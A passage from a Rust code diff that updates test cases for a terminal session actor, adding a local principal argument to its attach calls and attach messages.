         for payload in [b"first\n".as_slice(), b"second\n".as_slice()] {
             actor.on_output(payload);
@@ -4460,7 +5913,14 @@ mod tests {
             mut harness,
         } = build_actor_cfg("cat", None, "sh", Config::default());
         let reply = actor
-            .on_attach("c1".into(), AttachKind::Interactive, 0, 0, false)
+            .on_attach(
+                thegn_svc::control::LOCAL_PRINCIPAL.into(),
+                "c1".into(),
+                AttachKind::Interactive,
+                0,
+                0,
+                false,
+            )
             .expect("attach");
         assert_eq!(actor.emulator.size(), (24, 80), "0x0 attach is no size");
         let pty = actor.pty.master.get_size().expect("pty size");
@@ -4537,6 +5997,7 @@ mod tests {
         harness
             .msg_tx
             .send(SessionMsg::Attach {
+                principal: thegn_svc::control::LOCAL_PRINCIPAL.into(),
                 client_id: "late".into(),
                 kind: AttachKind::Interactive,
                 rows: 24,
